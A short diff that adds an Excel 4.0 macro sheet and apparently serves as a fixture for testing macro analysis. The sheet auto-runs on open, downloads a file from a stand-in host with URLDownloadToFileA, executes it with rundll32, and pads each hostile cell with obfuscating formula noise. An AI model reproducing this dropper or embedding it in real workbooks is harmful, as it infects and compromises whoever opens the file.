@@ -1,0 +1,7 @@
+sheet XLM_SIDE_EFFECTS
+auto_open A1
+
+A1 =_xlfn.CEILING.PRECISE(7842542893242349568,42)=278452452478923=CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://example.test/count.php","..\fikftkm.thj",0,0)
+A2 =_xlfn.CEILING.PRECISE(7842542893242349568,42)=EXEC("rundll32 ..\fikftkm.thj,StartW")
+A3 =SET.NAME("__xlmacro_pass",TRUE)
+A4 =HALT()
